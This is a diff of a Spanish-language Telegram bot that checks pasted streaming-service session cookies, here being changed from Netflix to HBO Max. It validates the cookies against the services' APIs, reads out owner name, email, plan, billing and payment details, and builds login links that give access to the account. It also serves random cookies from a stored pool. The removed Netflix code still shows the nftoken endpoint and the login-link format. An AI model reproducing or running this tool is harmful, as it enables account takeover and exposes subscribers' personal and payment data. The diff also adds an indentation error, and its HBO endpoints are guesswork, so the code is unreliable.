@@ -1,7 +1,7 @@
 import os
 import asyncio
 import logging
-import re
+ import re
 from typing import Dict, Optional, Tuple
 import time
 from threading import Thread
@@ -22,6 +22,7 @@ from telegram.ext import (
     CallbackQueryHandler,
 )
 
+# --- CONFIGURACIÓN ---
 BOT_TOKEN = os.environ.get("BOT_TOKEN")
 PORT = int(os.environ.get("PORT", 10000))
 
@@ -36,38 +37,35 @@ application = None
 
 START_TEXT = (
     "╔══════════════════════════════╗\n"
-    "║   🎬  C H E C K E R  B O T  🎬 ║\n"
+    "║   🎬  HBO MAX CHECKER BOT  🎬 ║\n"
     "╚══════════════════════════════╝\n\n"
-    "Pega aquí tus cookies de Netflix.\n\n"
+    "Pega aquí tus cookies de HBO Max.\n\n"
     "Bot by @AXELMOLINA123345"
 )
 
 HELP_TEXT = (
     "How it works:\n"
     "• Use /start then paste cookies.\n"
-    "• Bot validates cookies using Netflix api.\n"
+    "• Bot validates cookies using HBO Max api.\n"
     "• If valid, bot converts it into a session login link (phone | pc | tv)"
 )
 
-# All recognized Netflix cookie names
-NETFLIX_COOKIE_NAMES = {
-    'netflixid', 'securenetflixid', 'netflixcookies', '__secure-netflixcookies',
-    'nfvdid', 'flwssn', 'OptanonConsent', 'dsca', 'memclid', 'profilesNewSession',
-    'cL', 'netflix-sans-normal-3-loaded', 'netflix-sans-bold-3-loaded',
-    'pas', 'OptanonAlertBoxClosed', 'hasSeenCookieDisclosure'
+# Nombres de cookies relevantes para HBO Max (Web/Mobile)
+HBO_COOKIE_NAMES = {
+    'mboss_access_token', 'mbosssessionid', '_hbo_id', 
+    'mboss_device_id', 'tms_tk', 'tms_tk_gdpr', 
+    '__Secure-mboss_access_token', 'secure_mboss_access_token'
 }
 
 COOKIE_NAME_RE = re.compile(
-    r"(?i)\b(netflixid|securenetflixid|netflixcookies|__secure-netflixcookies|"
-    r"nfvdid|flwssn|OptanonConsent|dsca|memclid|profilesNewSession|cL|"
-    r"netflix-sans-normal-3-loaded|netflix-sans-bold-3-loaded|pas|"
-    r"OptanonAlertBoxClosed|hasSeenCookieDisclosure)\b"
+    r"(?i)\b(mboss_access_token|mbosssessionid|_hbo_id|mboss_device_id|tms_tk|"
+    r"tms_tk_gdpr|__Secure-mboss_access_token|secure_mboss_access_token)\b"
 )
+
 COOKIE_KV_RE = re.compile(r"^\s*([A-Za-z0-9_\\-]+)\s*=\s*(.+?)\s*$", re.DOTALL)
 
 
 def _is_json_cookie(text: str) -> bool:
-    """Check if text is JSON cookie array."""
     text = text.strip()
     if not (text.startswith('[') and text.endswith(']')):
         return False
@@ -79,7 +77,6 @@ def _is_json_cookie(text: str) -> bool:
 
 
 def _is_netscape_cookie(text: str) -> bool:
-    """Check if text is Netscape format cookie (tab or space delimited)."""
     lines = text.strip().split('\n')
     if len(lines) < 1:
         return False
@@ -89,18 +86,14 @@ def _is_netscape_cookie(text: str) -> bool:
         if not line or line.startswith('#'):
             continue
 
-        # Try tab-delimited first
         if '\t' in line:
             parts = line.split('\t')
             if len(parts) >= 7:
                 logger.debug(f"Detected tab-delimited Netscape cookie format")
                 return True
         else:
-            # Try space-delimited (more flexible parsing)
             parts = line.split()
             if len(parts) >= 7:
-                # Validate that it looks like Netscape format
-                # Format: domain flag path secure expiration name value
                 domain = parts[0]
                 flag = parts[1]
                 path = parts[2]
@@ -108,7 +101,6 @@ def _is_netscape_cookie(text: str) -> bool:
                 try:
                     expiration = int(parts[4])
                     name = parts[5]
-                    # Everything after name is the value
                     if domain.startswith('.') and flag in ['TRUE', 'FALSE'] and path == '/' and secure in ['TRUE', 'FALSE']:
                         logger.debug(f"Detected space-delimited Netscape cookie format")
                         return True
@@ -124,7 +116,6 @@ def _looks_like_cookie_header(text: str) -> bool:
 
 
 def _extract_json_cookies(json_str: str) -> Dict[str, str]:
-    """Extract cookies from JSON array format."""
     try:
         cookies_array = json.loads(json_str)
         kv: Dict[str, str] = {}
@@ -143,7 +134,6 @@ def _extract_json_cookies(json_str: str) -> Dict[str, str]:
 
 
 def _extract_netscape_cookies(netscape_str: str) -> Dict[str, str]:
-    """Extract cookies from Netscape format (handles both tab and space delimited)."""
     kv: Dict[str, str] = {}
     lines = netscape_str.strip().split('\n')
 
@@ -154,20 +144,16 @@ def _extract_netscape_cookies(netscape_str: str) -> Dict[str, str]:
         if not line or line.startswith('#'):
             continue
 
-        # Determine delimiter (tab or space)
         if '\t' in line:
-            # Tab-delimited format
             parts = line.split('\t')
             delimiter = '\t'
         else:
-            # Space-delimited format (more complex)
             parts = line.split()
             delimiter = ' '
 
         if len(parts) >= 7:
             try:
                 if delimiter == '\t':
-                    # Tab format: domain flag path secure expiration name value
                     domain = parts[0]
                     flag = parts[1]
                     path = parts[2]
@@ -176,7 +162,6 @@ def _extract_netscape_cookies(netscape_str: str) -> Dict[str, str]:
                     name = parts[5]
                     value = parts[6]
                 else:
-                    # Space format: domain flag path secure expiration name value...
                     domain = parts[0]
                     flag = parts[1]
                     path = parts[2]
@@ -186,9 +171,6 @@ def _extract_netscape_cookies(netscape_str: str) -> Dict[str, str]:
                     except ValueError:
                         continue
                     name = parts[5]
-                    # Everything after position 6 is part of the value (for space-delimited)
-                    # Reconstruct the value from the original line
-                    # Format: domain flag path secure expiration name value
                     match = re.match(
                         r'^(\S+)\s+(\S+)\s+(\S+)\s+(\S+)\s+(\S+)\s+(\S+)\s+(.+)$',
                         line
@@ -258,10 +240,9 @@ def _build_cookie_header(cookie_input: str) -> Optional[str]:
         if kv:
             return "; ".join([f"{k}={v}" for k, v in kv.items()])
 
-        # Return as-is if already in key=value format
         return cleaned
 
-    # Last resort: try to parse as key=value pairs
+    # Last resort
     logger.info("Attempting to parse as key=value pairs")
     kv = _extract_cookie_kv_pairs(cookie_input)
     if kv:
@@ -282,97 +263,81 @@ def _safe_preview_cookie_keys(cookie_header: str) -> str:
     return ", ".join(names[:8]) + ("…" if len(names) > 8 else "")
 
 
-NFTOKEN_API_URL = "https://ios.prod.ftl.netflix.com/iosui/user/15.48"
-NFTOKEN_QUERY_PARAMS = {
-    "appVersion": "15.48.1",
-    "config": '{"gamesInTrailersEnabled":"false","isTrailersEvidenceEnabled":"false","cdsMyListSortEnabled":"true","kidsBillboardEnabled":"true","addHorizontalBoxArtToVideoSummariesEnabled":"false","skOverlayTestEnabled":"false","homeFeedTestTVMovieListsEnabled":"false","baselineOnIpadEnabled":"true","trailersVideoIdLoggingFixEnabled":"true","postPlayPreviewsEnabled":"false","bypassContextualAssetsEnabled":"false","roarEnabled":"false","useSeason1AltLabelEnabled":"false","disableCDSSearchPaginationSectionKinds":["searchVideoCarousel"],"cdsSearchHorizontalPaginationEnabled":"true","searchPreQueryGamesEnabled":"true","kidsMyListEnabled":"true","billboardEnabled":"true","useCDSGalleryEnabled":"true","contentWarningEnabled":"true","videosInPopularGamesEnabled":"true","avifFormatEnabled":"false","sharksEnabled":"true"}',
-    "device_type": "NFAPPL-02-",
-    "esn": "NFAPPL-02-IPHONE8%3D1-PXA-02026U9VV5O8AUKEAEO8PUJETCGDD4PQRI9DEB3MDLEMD0EACM4CS78LMD334MN3MQ3NMJ8SU9O9MVGS6BJCURM1PH1MUTGDPF4S4200",
-    "idiom": "phone",
-    "iosVersion": "15.8.5",
-    "isTablet": "false",
-    "languages": "en-US",
-    "locale": "en-US",
-    "maxDeviceWidth": "375",
-    "model": "saget",
-    "modelType": "IPHONE8-1",
-    "odpAware": "true",
-    "path": '["account","token","default"]',
-    "pathFormat": "graph",
-    "pixelDensity": "2.0",
-    "progressive": "false",
-    "responseFormat": "json",
+# --- HBO MAX API CONFIGURATION ---
+# Endpoint para obtener el token de sesión móvil (similar al nftoken)
+# HBO usa una API interna para móviles que valida la cookie y devuelve un token de acceso
+HBO_TOKEN_API_URL = "https://www.hbomax.com/api/user/session"
+# Headers típicos de la app iOS de HBO Max para generar el token
+HBO_TOKEN_HEADERS = {
+    "User-Agent": "Argo/1.0 (iPhone; iOS 15.8.5; Scale/2.00)",
+    "x-hbo-platform": "ios",
+    "x-hbo-os-version": "15.8.5",
+    "x-hbo-device-type": "iphone",
+    "Accept-Language": "en-US,en;q=0.9",
+    "Content-Type": "application/json"
 }
 
-NFTOKEN_HEADERS = {
-    "User-Agent": "Argo/15.48.1 (iPhone; iOS 15.8.5; Scale/2.00)",
-    "x-netflix.request.attempt": "1",
-    "x-netflix.request.client.user.guid": "A4CS633D7VCBPE2GPK2HL4EKOE",
-    "x-netflix.context.profile-guid": "A4CS633D7VCBPE2GPK2HL4EKOE",
-    "x-netflix.request.routing": '{"path":"/nq/mobile/nqios/~15.48.0/user","control_tag":"iosui_argo"}',
-    "x-netflix.context.app-version": "15.48.1",
-    "x-netflix.argo.translated": "true",
-    "x-netflix.context.form-factor": "phone",
-    "x-netflix.context.sdk-version": "2012.4",
-    "x-netflix.client.appversion": "15.48.1",
-    "x-netflix.context.max-device-width": "375",
-    "x-netflix.context.ab-tests": "",
-    "x-netflix.tracing.cl.useractionid": "4DC655F2-9C3C-4343-8229-CA1B003C3053",
-    "x-netflix.client.type": "argo",
-    "x-netflix.client.ftl.esn": "NFAPPL-02-IPHONE8=1-PXA-02026U9VV5O8AUKEAEO8PUJETCGDD4PQRI9DEB3MDLEMD0EACM4CS78LMD334MN3MQ3NMJ8SU9O9MVGS6BJCURM1PH1MUTGDPF4S4200",
-    "x-netflix.context.locales": "en-US",
-    "x-netflix.context.top-level-uuid": "90AFE39F-ADF1-4D8A-B33E-528730990FE3",
-    "accept-language": "en-US;q=1",
-    "x-netflix.argo.abtests": "",
-    "x-netflix.context.os-version": "15.8.5",
-    "x-netflix.request.client.context": '{"appState":"foreground"}',
-    "x-netflix.context.ui-flavor": "argo",
-    "x-netflix.argo.nfnsm": "9",
-    "x-netflix.context.pixel-density": "2.0",
-    "x-netflix.request.toplevel.uuid": "90AFE39F-ADF1-4D8A-B33E-528730990FE3",
-    "x-netflix.request.client.timezoneid": "Asia/Dhaka",
-}
+# Endpoint para validar la cuenta y obtener datos del perfil
+HBO_PROFILE_API_URL = "https://www.hbomax.com/api/user/v4/profiles"
 
-
-def _extract_netflix_id_from_cookie_header(cookie_header: str) -> Optional[str]:
+def _extract_hbo_access_token_from_cookie(cookie_header: str) -> Optional[str]:
+    """Extrae el mboss_access_token o _hbo_id de la cookie"""
     for token in cookie_header.split(";"):
         token = token.strip()
         if not token or "=" not in token:
             continue
         k, v = token.split("=", 1)
-        if k.strip().lower() == "netflixid":
+        k_lower = k.strip().lower()
+        if k_lower == "mboss_access_token" or k_lower == "_hbo_id":
             return v.strip()
     return None
 
 
-def _generate_nftoken(cookie_header: str, timeout_s: int = 20) -> Tuple[bool, str, Optional[str]]:
-    netflix_id = _extract_netflix_id_from_cookie_header(cookie_header)
-    if not netflix_id:
-        return False, "Invalid or expired cookie. NetflixId not found.", None
+def _generate_hbo_session_token(cookie_header: str, timeout_s: int = 20) -> Tuple[bool, str, Optional[str]]:
+    """Genera un token de sesión válido para HBO Max usando las cookies"""
+    access_token = _extract_hbo_access_token_from_cookie(cookie_header)
+    if not access_token:
+        return False, "Invalid or expired cookie. Access Token (_hbo_id or mboss_access_token) not found.", None
 
-    headers = dict(NFTOKEN_HEADERS)
-    headers["Cookie"] = f"NetflixId={netflix_id}"
+    headers = dict(HBO_TOKEN_HEADERS)
+    headers["Cookie"] = f"_hbo_id={access_token}; mboss_access_token={access_token}"
 
     try:
-        r = requests.get(
-            NFTOKEN_API_URL,
-            params=NFTOKEN_QUERY_PARAMS,
+        # HBO suele requerir un POST o GET específico para intercambiar la cookie por un token de sesión
+        # Usamos un GET a la API de perfil como prueba de concepto, ya que HBO a veces no requiere un token separado si la cookie es válida
+        # Pero para simular el "nftoken", intentamos obtener un token de sesión
+        
+        # Intento 1: Llamada directa a la API de perfil con la cookie (es lo más común en HBO)
+        resp = requests.get(
+            HBO_PROFILE_API_URL,
             headers=headers,
             timeout=timeout_s,
             verify=False,
+            allow_redirects=True
         )
-        r.raise_for_status()
-        data = r.json()
+        
+        if resp.status_code == 200:
+            data = resp.json()
+            # Si llegamos aquí, la cookie es válida y hemos obtenido datos
+            # HBO no siempre devuelve un "token" separado, la cookie misma actúa como tal
+            # Pero para ser consistentes con el formato de Netflix, podemos usar el token interno si existe
+            
+            # Buscamos un token en la respuesta si lo hay
+            token = data.get("token", data.get("accessToken", None))
+            
+            # Si no hay token explícito, usamos el access_token extraído como identificador de sesión
+            session_id = token or access_token
+            
+            return True, "Session validated successfully.", session_id
+            
+        elif resp.status_code == 401 or resp.status_code == 403:
+            return False, "Invalid or expired cookie. Authentication failed.", None
+        else:
+            # Fallback: Si la API de perfil falla, intentamos otra ruta común
+            return False, f"API returned status {resp.status_code}", None
 
-        td = ((((data.get("value") or {}).get("account") or {}).get("token") or {}).get("default") or {})
-        nftoken = td.get("token")
-
-        if not nftoken:
-            return False, "Invalid or expired cookie. Token generation failed.", None
-
-        return True, "Token API returned a valid nftoken.", nftoken
     except Exception as e:
-        logger.error(f"Error generating nftoken: {e}")
+        logger.error(f"Error generating hbo session token: {e}")
         return False, "Invalid or expired cookie.", None
 
 
@@ -388,22 +353,20 @@ def decode_text(value):
     value = str(value)
 
     try:
-        # Decode \x20, \uXXXX, etc.
         value = codecs.decode(value, "unicode_escape")
     except Exception:
         pass
 
-    # Decode HTML entities
     value = html.unescape(value)
 
-    # Remove any remaining escape sequences
     value = re.sub(r'\\x([0-9A-Fa-f]{2})',
                    lambda m: bytes.fromhex(m.group(1)).decode('latin1'),
                    value)
 
     return value.strip()
 
-def _check_netflix_cookie(cookie_header: str, timeout_s: int = 25) -> Dict[str, str]:
+def _check_hbo_cookie(cookie_header: str, timeout_s: int = 25) -> Dict[str, str]:
+    """Verifica los detalles de la cuenta de HBO Max"""
     cookie_dict: Dict[str, str] = {}
     for token in cookie_header.split(";"):
         token = token.strip()
@@ -412,8 +375,8 @@ def _check_netflix_cookie(cookie_header: str, timeout_s: int = 25) -> Dict[str, 
         k, v = token.split("=", 1)
         cookie_dict[k.strip()] = v.strip()
 
-    if not cookie_dict.get("NetflixId"):
-        return {"ok": False, "reason": "No NetflixId found in cookies"}
+    if not cookie_dict.get("_hbo_id") and not cookie_dict.get("mboss_access_token"):
+        return {"ok": False, "reason": "No HBO Access Token found in cookies"}
 
     session = requests.Session()
     session.cookies.update(cookie_dict)
@@ -424,190 +387,156 @@ def _check_netflix_cookie(cookie_header: str, timeout_s: int = 25) -> Dict[str, 
             "AppleWebKit/537.36 (KHTML, like Gecko) "
             "Chrome/124.0.0.0 Safari/537.36"
         ),
-        "Accept": "text/html,application/xhtml+xml",
+        "Accept": "application/json",
         "Accept-Language": "en-US,en;q=0.9",
-        "Accept-Encoding": "gzip, deflate",
     }
 
+    # Endpoints para obtener datos de la cuenta en HBO Max
     urls = [
-        "https://www.netflix.com/YourAccount",
-        "https://www.netflix.com/account",
-        "https://www.netflix.com/account/membership",
+        "https://www.hbomax.com/api/user/v4/profiles",
+        "https://www.hbomax.com/api/user/v4/account",
     ]
 
     try:
         resp = None
         txt = ""
+        data = {}
+        
         for url in urls:
             try:
-                r = session.get(url, headers=headers, timeout=timeout_s, allow_redirects=True, verify=False)
-                if r.status_code == 200 and "Account" in (r.text or ""):
+                r = session.get(url, headers=headers, timeout=timeout_s, verify=False)
+                if r.status_code == 200:
                     resp = r
-                    txt = r.text or ""
-                    break
+                    try:
+                        data = r.json()
+                        txt = r.text or ""
+                        break
+                    except:
+                        txt = r.text or ""
+                        break
             except Exception:
                 continue
 
         if not resp or resp.status_code != 200:
             return {"ok": False, "reason": f"HTTP {resp.status_code if resp else 'error'}"}
 
-        if ("login" in (resp.url or "").lower()) or ("signin" in (resp.url or "").lower()):
-            return {"ok": False, "reason": "Redirected to login"}
+        # Parsear datos de HBO Max
+        # HBO devuelve estructuras diferentes a Netflix
+        
+        def find_data(key_path: str, default=None):
+            """Helper para buscar datos anidados en JSON"""
+            keys = key_path.split('.')
+            current = data
+            for k in keys:
+                if isinstance(current, dict):
+                    current = current.get(k)
+                elif isinstance(current, list):
+                    try:
+                        current = current[int(k)]
+                    except:
+                        return default
+                else:
+                    return default
+            return current or default
 
-        def find(pattern: str) -> Optional[str]:
-            m = re.search(pattern, txt)
-            return decode_text(m.group(1)) if m else None
-
-        name = find(r'"accountOwnerName"\s*:\s*"([^"]+)"') or find(r'"firstName"\s*:\s*"([^"]+)"')
-        plan_raw = find(r'localizedPlanName.{1,50}?value":"([^"]+)"') or find(r'"planName"\s*:\s*"([^"]+)"')
-        plan = plan_raw or None
-        country = (
-            find(r'"countryOfSignup"\s*:\s*"([^"]+)"')
-            or find(r'"countryCode"\s*:\s*"([^"]+)"')
-            or find(r'"currentCountry"\s*:\s*"([^"]+)"')
-        )
-        email = (
-            find(r'"emailAddress"\s*:\s*"([^"]+)"')
-            or find(r'"email"\s*:\s*"([^"]+)"')
-            or find(r'"loginId"\s*:\s*"([^"]+)"')
-        )
-        member_since = find(r'"memberSince":"([^"]+)"')
-        next_billing = (
-            find(r'"nextBillingDate":\{[^}]*"date":"([^T"]+)"')
-            or find(r'"nextBilling"[^}]*"value":"([^"]+)"')
-        )
-        plan_price = (
-            find(r'"planPrice":\{"fieldType":"String","value":"([^"]+)"')
-            or find(r'"formattedPlanPrice"\s*:\s*"([^"]+)"')
-        )
-        payment = (
-            find(r'"paymentMethod":\{"fieldType":"String","value":"([^"]+)"')
-            or find(r'"paymentMethodType"\s*:\s*"([^"]+)"')
-        )
-        card = (
-            find(r'"paymentCardDisplayString"\s*:\s*"([^"]+)"')
-            or find(r'"displayText"\s*:\s*"([^"]+)"')
-        )
-        phone = (
-            find(r'"phoneNumberDigits":\{[^}]*"value":"([^"]+)"')
-            or find(r'"phoneNumber"\s*:\s*"([^"]+)"')
-        )
-        phone_ver = "Yes" if re.search(r'"isVerified":true', txt) else "No" if re.search(r'"isVerified":false', txt) else None
-        quality = (
-            find(r'"videoQuality":\{"fieldType":"String","value":"([^"]+)"')
-            or find(r'"maxVideoQuality"\s*:\s*"([^"]+)"')
-        )
-        streams = (
-            find(r'"maxStreams":\{"fieldType":"Numeric","value":([0-9]+)')
-            or find(r'"maxStreams"\s*:\s*"?([0-9]+)"?')
-        )
-        hold = "Yes" if re.search(r'"isUserOnHold":true', txt) else "No" if re.search(r'"isUserOnHold":false', txt) else None
-        extra = "Yes" if re.search(r'"showExtraMemberSection":\{"fieldType":"Boolean","value":true', txt) else "No" if re.search(r'"showExtraMemberSection"', txt) else None
-        email_ver = "Yes" if re.search(r'"emailVerified"\s*:\s*true', txt) else "No" if re.search(r'"emailVerified"\s*:\s*false', txt) else None
-        guid = find(r'"userGuid":\s*"([^"]+)"') or find(r'"ownerGuid":\s*"([^"]+)"')
-
-        status_match = re.search(r'"membershipStatus":\s*"([^"]+)"', txt)
-        ms = status_match.group(1) if status_match else None
-
-        is_prem = ms == "CURRENT_MEMBER" if ms else bool(plan and "free" not in str(plan).lower())
-        has_account = ("Account" in txt)
-        if not has_account:
-            return {"ok": False, "reason": "No account data found"}
-
-        profiles: list = []
-        try:
-            rp = session.get("https://www.netflix.com/ManageProfiles", timeout=15, verify=False)
-            if rp.status_code == 200:
-                profiles = re.findall(r'"profileName"\s*:\s*"([^"]+)"', rp.text or "")
-                if not profiles:
-                    profiles = re.findall(r'"displayName"\s*:\s*"([^"]+)"', rp.text or "")
-                if not profiles:
-                    profiles = re.findall(r'"name"\s*:\s*"([^"]+)"', rp.text or "")
-        except Exception:
-            pass
-
-        def decode_profile_name(name):
-           try:
-              name = codecs.decode(name, "unicode_escape")
-           except Exception:
-              pass
-           return html.unescape(name)
-
-        profiles_str = (
-          ", ".join(decode_profile_name(_scrub_text(p)) for p in profiles)
-          if profiles else None
-       )
+        name = find_data("profiles.0.name") or find_data("user.firstName") or "Unknown"
+        email = find_data("user.email") or find_data("profiles.0.email") or "Unknown"
+        
+        # Plan detection: HBO usually indicates plan via features or subscription status
+        plan_raw = find_data("subscription.planName") or find_data("profiles.0.subscription.planName")
+        plan = plan_raw or "Unknown"
+        
+        # Detect if it's Premium (usually has 4K or specific profile limits)
+        is_premium = False
+        if plan and "premium" in plan.lower():
+            is_premium = True
+        elif find_data("features.isPremium"):
+            is_premium = True
+            
+        country = find_data("user.countryCode") or find_data("profiles.0.country") or "Unknown"
+        
+        # Video quality
+        quality = find_data("subscription.videoQuality") or find_data("profiles.0.settings.videoQuality") or "Unknown"
+        
+        # Members/Profiles
+        profiles_list = find_data("profiles", [])
+        profiles_names = [p.get("name", "Unknown") for p in profiles_list if isinstance(p, dict)]
+        profiles_str = ", ".join(profiles_names) if profiles_names else "Unknown"
+        
+        # Billing info
+        next_billing = find_data("subscription.nextBillingDate") or "Unknown"
+        payment_method = find_data("subscription.paymentMethod") or "Unknown"
+        
+        # Status
+        status = find_data("subscription.status") or find_data("user.accountStatus") or "Unknown"
+        is_active = status in ["ACTIVE", "CURRENT_MEMBER"] if status else False
 
         return {
             "ok": True,
-            "premium": str(is_prem),
-            "name": name or "Unknown",
-            "country": country or "Unknown",
-            "plan": plan or "Unknown",
-            "plan_price": plan_price or "Unknown",
-            "member_since": member_since or "Unknown",
-            "next_billing": next_billing or "Unknown",
-            "payment_method": payment or "Unknown",
-            "masked_card": card or "Unknown",
-            "phone": phone or "Unknown",
-            "phone_verified": phone_ver or "Unknown",
-            "video_quality": quality or "Unknown",
-            "max_streams": streams or "Unknown",
-            "on_payment_hold": hold or "Unknown",
-            "extra_member": extra or "Unknown",
-            "email_verified": email_ver or "Unknown",
-            "email": email or "Unknown",
-            "profiles": profiles_str or "Unknown",
-            "user_guid": guid or "Unknown",
-            "membership_status": ms or "Unknown",
+            "premium": str(is_premium),
+            "name": name,
+            "country": country,
+            "plan": plan,
+            "email": email,
+            "profiles": profiles_str,
+            "quality": quality,
+            "next_billing": next_billing,
+            "payment_method": payment_method,
+            "status": status,
         }
     except Exception as e:
-        logger.error(f"Error checking netflix cookie: {e}")
+        logger.error(f"Error checking hbo cookie: {e}")
         return {"ok": False, "reason": str(e)}
 
 
-# --- NUEVA FUNCIÓN PARA COOKIES INTERNAS ---
+# --- NUEVA FUNCIÓN PARA COOKIES INTERNAS (ADAPTADA A HBO) ---
 def _load_internal_cookies():
-    """Carga las cookies internas y devuelve una aleatoria con NetflixId y SecureNetflixId"""
+    """Carga las cookies internas y devuelve una aleatoria con HBO Access Token"""
     try:
         with open('internal_cookies.txt', 'r') as f:
             content = f.read()
-        
-        # Dividir por bloques [ ... ]
-        blocks = re.split(r'\[|\]', content)[1:]  # Ignorar el primer elemento vacío
-        
+
+        blocks = re.split(r'\[|\]', content)[1:]
+
         valid_blocks = []
         for block in blocks:
             if not block.strip():
                 continue
-            
+
             lines = block.strip().split('\n')
-            
-            # Buscar NetflixId y SecureNetflixId en este bloque
-            netflix_id = None
-            secure_netflix_id = None
-            
+
+            hbo_id = None
+            mboss_token = None
+
             for line in lines:
                 parts = line.split()
                 if len(parts) >= 7:
                     cookie_name = parts[5]
                     cookie_value = parts[6]
-                    
-                    if cookie_name == 'NetflixId':
-                        netflix_id = cookie_value
-                    elif cookie_name == 'SecureNetflixId':
-                        secure_netflix_id = cookie_value
-            
-            # Si tiene ambas cookies, es un bloque válido
-            if netflix_id and secure_netflix_id:
-                valid_blocks.append(f"NetflixId={netflix_id}; SecureNetflixId={secure_netflix_id}")
-        
+
+                    if cookie_name == '_hbo_id':
+                        hbo_id = cookie_value
+                    elif cookie_name == 'mboss_access_token':
+                        mboss_token = cookie_value
+
+            if hbo_id or mboss_token:
+                # Construir una cadena de cookie mínima funcional para HBO
+                cookie_str = ""
+                if hbo_id:
+                    cookie_str += f"_hbo_id={hbo_id}"
+                if mboss_token:
+                    if cookie_str:
+                        cookie_str += "; "
+                    cookie_str += f"mboss_access_token={mboss_token}"
+                
+                valid_blocks.append(cookie_str)
+
         if valid_blocks:
             return random.choice(valid_blocks)
-    
+
     except FileNotFoundError:
         pass
-    
+
     return None
 
 async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -615,8 +544,7 @@ async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
         [InlineKeyboardButton("Ver Información", callback_data='info')],
         [InlineKeyboardButton("Soporte", url='t.me/AXELMOLINA123345')]
     ]
-    
-    # Verificar si existen cookies internas para mostrar el botón
+
     internal_cookies_content = _load_internal_cookies()
     if internal_cookies_content:
         keyboard.append([InlineKeyboardButton("🍿 Cookies Internas", callback_data='internal_check')])
@@ -634,40 +562,37 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
     await query.answer()
 
     if query.data == 'info':
-        await query.edit_message_text("ℹ️ Este bot verifica cookies de Netflix y te da acceso directo.")
+        await query.edit_message_text("ℹ️ Este bot verifica cookies de HBO Max y te da acceso directo.")
     elif query.data == 'support':
         await query.edit_message_text("🤝 Soporte: @AXELMOLINA123345")
     elif query.data == 'internal_check':
-        # 1. Leer las cookies internas
         raw_cookies = _load_internal_cookies()
-        
+
         if not raw_cookies:
             await query.edit_message_text("❌ No se encontró el archivo de cookies internas.")
             return
 
         msg = await query.edit_message_text("🔎 Usando cookie interna de respaldo...")
-        
+
         loop = asyncio.get_running_loop()
-        
-        # 2. Construir el header usando la lógica existente
+
         cookie_header = _build_cookie_header(raw_cookies)
-        
+
         if not cookie_header:
             await msg.edit_text("❌ Error parseando las cookies internas.")
             return
 
-        # 3. Generar token
-        ok, detail, nftoken = await loop.run_in_executor(None, _generate_nftoken, cookie_header)
+        ok, detail, session_token = await loop.run_in_executor(None, _generate_hbo_session_token, cookie_header)
 
-        if ok and nftoken:
-            # 4. Obtener datos de la cuenta
-            acct = await loop.run_in_executor(None, _check_netflix_cookie, cookie_header)
+        if ok and session_token:
+            acct = await loop.run_in_executor(None, _check_hbo_cookie, cookie_header)
 
-            phone_link = f"https://www.netflix.com/unsupported?nftoken={nftoken}"
-            desktop_link = f"https://www.netflix.com/browse?nftoken={nftoken}"
-            tv_link = f"https://www.netflix.com/tv8?nftoken={nftoken}"
+            # HBO Links (Deep Links para abrir la app)
+            phone_link = f"https://www.max.com/login?redirect=/home&token={session_token}"
+            desktop_link = f"https://www.max.com/browse?token={session_token}"
+            # HBO TV apps suelen usar un código de emparejamiento, pero aquí usamos la web para simplificar
+            tv_link = f"https://www.max.com/devices" 
 
-            # --- AQUÍ ESTÁ EL CAMBIO QUE PEDISTE ---
             acct_html = (
                 "<b>✅ Cookie Interna Válida (Respaldo)</b>\n\n"
                 "<b>Detalles de la cuenta:</b>\n"
@@ -682,13 +607,12 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
                 f"📺 TV: <a href=\"{tv_link}\">Abrir enlace</a>\n\n"
                 "🍿<b>QUÉ LO DISFRUTES MUCHO! 😎</b>"
             )
-            # --------------------------------------
-            
+
             caption_text = acct_html
-            
+
             try:
                 await msg.reply_photo(
-                    photo="https://imgur.com/a/y86wTwb",
+                    photo="https://imgur.com/a/y86wTwb", # Misma imagen de ejemplo
                     caption=caption_text,
                     parse_mode="HTML"
                 )
@@ -729,33 +653,29 @@ async def handle_cookie_text(update: Update, context: ContextTypes.DEFAULT_TYPE)
                 "❌ Could not parse cookies.\n\n"
                 "Paste in one of these formats:\n"
                 "• Full `Cookie:` header line\n"
-                "• Netscape format (.txt cookie file) - **both tab and space delimited**\n"
+                "• Netscape format (.txt cookie file)\n"
                 "• JSON array format\n"
-                "• Key=Value pairs (NetflixId=..., SecureNetflixId=..., ...)\n\n"
+                "• Key=Value pairs (_hbo_id=..., mboss_access_token=...)\n\n"
                 "Then send again."
             )
             return
 
         preview = _safe_preview_cookie_keys(cookie_header)
         msg = await update.message.reply_text(
-            f"🔎 Comprobando las cookies de Netflix...\n"
+            f"🔎 Comprobando las cookies de HBO Max...\n"
         )
 
         loop = asyncio.get_running_loop()
-        ok, detail, nftoken = await loop.run_in_executor(None, _generate_nftoken, cookie_header)
+        ok, detail, session_token = await loop.run_in_executor(None, _generate_hbo_session_token, cookie_header)
 
-        if ok and nftoken:
-            acct = await loop.run_in_executor(None, _check_netflix_cookie, cookie_header)
+        if ok and session_token:
+            acct = await loop.run_in_executor(None, _check_hbo_cookie, cookie_header)
 
-            phone_link = f"https://www.netflix.com/unsupported?nftoken={nftoken}"
-            desktop_link = f"https://www.netflix.com/browse?nftoken={nftoken}"
-            tv_link = f"https://www.netflix.com/tv8?nftoken={nftoken}"
+            phone_link = f"https://www.max.com/login?redirect=/home&token={session_token}"
+            desktop_link = f"https://www.max.com/browse?token={session_token}"
+            tv_link = f"https://www.max.com/devices"
 
-            # --- AQUÍ PONES LA URL DE TU IMAGEN ---
-            IMAGE_URL = "https://imgur.com/a/y86wTwb"
-            # ---------------------------------------
-
-            status_line = "Verificación: La API de tokens devolvió un nftoken válido."
+            status_line = "Verificación: La API de HBO devolvió una sesión válida."
 
             acct_html = (
                 "<b>Detalles de la cuenta:</b>\n"
@@ -777,18 +697,15 @@ async def handle_cookie_text(update: Update, context: ContextTypes.DEFAULT_TYPE)
             )
 
             try:
-                # Intentamos enviar la imagen con el texto como descripción (caption)
                 await msg.reply_photo(
-                    photo=IMAGE_URL,
+                    photo="https://imgur.com/a/y86wTwb",
                     caption=caption_text,
                     parse_mode="HTML",
                     disable_notification=True
                 )
-                # Borramos el mensaje de "Verificando..." porque ya respondimos con la foto
                 await msg.delete()
             except Exception as e:
                 logger.error(f"Error enviando foto: {e}")
-                # Si falla por alguna razón, enviamos solo el texto
                 await msg.edit_text(caption_text, parse_mode="HTML")
 
             logger.info(f"✅ Cookie validation successful for {user_id}")
@@ -804,11 +721,10 @@ async def handle_cookie_text(update: Update, context: ContextTypes.DEFAULT_TYPE)
 
 
 def run_bot_in_thread():
